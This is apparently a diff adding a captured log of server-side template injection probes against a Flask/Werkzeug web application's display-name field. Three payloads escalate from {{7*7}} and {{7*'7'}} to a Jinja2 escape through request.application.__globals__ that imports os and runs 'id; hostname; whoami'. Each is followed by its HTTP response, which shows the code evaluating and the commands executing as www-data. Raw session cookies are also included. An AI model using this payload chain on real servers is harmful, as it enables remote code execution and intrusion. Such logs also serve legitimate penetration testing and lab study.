@@ -1,0 +1,58 @@
+=== payload: {{7*7}} ===
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.8 Python/3.10.18
+Date: Sat, 19 Dec 2026 15:13:09 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4388
+Vary: Cookie
+Set-Cookie: session=.eJxFjUEKwyAURK8S_jIkoIE2wQsUus0B5DfaRhI16HdRxLvXFEpXMzzeMBmUiceOb-nQahCQ89iOpUAHr6QjgciwrHrZfCKpkE5lYMO1Z1PPebWeJkT6je81YoU7_tlsDa2VBe-tdMk-dADB2aUDMmeFmdApDKq5fQ9L-QAg2zCT.ayafBQ.Qw3StVDTZbLs8daMLawoVN4SMas; HttpOnly; Path=/
+Connection: close
+--- body excerpts ---
+41:                    <div class="alert alert-success alert-dismissible fade show border-0 shadow-sm" role="alert">
+43:                        <button type="button" class="btn-close" data-bs-dismiss="alert" aria-label="Close"></button>
+56:                <div class="alert alert-info border-0 shadow-sm mb-4">
+57:                    <h5 class="alert-heading fw-bold"><i class="bi bi-info-circle me-2"></i>Welcome Back, 49!</h5>
+64:                        <input type="text" class="form-control form-control-lg" id="display_name" name="display_name" value="49" required>
+--- dashboard greeting ---
+12:    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@300;400;600;700&display=swap" rel="stylesheet">
+49:                    <h1 class="fw-bold display-6 mb-1">Welcome, {{7*7}}!</h1>
+=== payload: {{7*'7'}} ===
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.8 Python/3.10.18
+Date: Sat, 19 Dec 2026 15:13:10 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4398
+Vary: Cookie
+Set-Cookie: session=.eJxFjUEKwyAURK9S_iYQEtBAm-IFCt3mAPIbbSONGvS7KOLdYwqlqxkeb5gMysRtxY90aDUIyHlsm7EpBTp4JR0JRIZ50fPbJ5IK6ZAGNlx6du05r9bThEi_-b1GrHDFP5usoaWy4L2VLtmHDiA4O3dA5qgwETqFQZ1u38NSdlbkMOE.ayafBg.uvEyBlfHKQQlpdfQQRVluXEihnA; HttpOnly; Path=/
+Connection: close
+--- body excerpts ---
+41:                    <div class="alert alert-success alert-dismissible fade show border-0 shadow-sm" role="alert">
+43:                        <button type="button" class="btn-close" data-bs-dismiss="alert" aria-label="Close"></button>
+56:                <div class="alert alert-info border-0 shadow-sm mb-4">
+57:                    <h5 class="alert-heading fw-bold"><i class="bi bi-info-circle me-2"></i>Welcome Back, 7777777!</h5>
+64:                        <input type="text" class="form-control form-control-lg" id="display_name" name="display_name" value="7777777" required>
+--- dashboard greeting ---
+12:    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@300;400;600;700&display=swap" rel="stylesheet">
+49:                    <h1 class="fw-bold display-6 mb-1">Welcome, {{7*&#39;7&#39;}}!</h1>
+=== payload: {{request.application.__globals__.__builtins__.__import__('os').popen('id; hostname; whoami').read()}} ===
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.8 Python/3.10.18
+Date: Sat, 19 Dec 2026 15:13:11 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 4536
+Vary: Cookie
+Set-Cookie: session=.eJxFjtFqwzAMRX8l6CUptCEpbIz0Awp77QcIJfYaMdvybIVSQv59zsbYk67OFbp3BcM5OnpiIG9hgHVN9muxWVuK0fFEyhJaxLuTkVxGLHpc2CmH34V9lKSITS25PrRRog1NzeZSzZJ1_3qpHrOQ5-ImS6Y5bBsc4b6HwLDCNNvpUxZFQ7o3OHfn11P3dur7cvXBKetft_cycoGO_tnNs86FJRGPYfGjTTD03csRlHcJN6VgKJnq-hO4bd80DlOf.ayafBw.F5wtbfObUPyalgInN-me2FzYdj0; HttpOnly; Path=/
+Connection: close
+--- body excerpts ---
+41:                    <div class="alert alert-success alert-dismissible fade show border-0 shadow-sm" role="alert">
+43:                        <button type="button" class="btn-close" data-bs-dismiss="alert" aria-label="Close"></button>
+56:                <div class="alert alert-info border-0 shadow-sm mb-4">
+57:                    <h5 class="alert-heading fw-bold"><i class="bi bi-info-circle me-2"></i>Welcome Back, uid=33(www-data) gid=33(www-data) groups=33(www-data)
+58:06649600ceb2
+59:www-data
+67:                        <input type="text" class="form-control form-control-lg" id="display_name" name="display_name" value="uid=33(www-data) gid=33(www-data) groups=33(www-data)
+68:06649600ceb2
+69:www-data
+--- dashboard greeting ---
+12:    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@300;400;600;700&display=swap" rel="stylesheet">
+49:                    <h1 class="fw-bold display-6 mb-1">Welcome, {{request.application.__globals__.__builtins__.__import__(&#39;os&#39;).popen(&#39;id; hostname; whoami&#39;).read()}}!</h1>
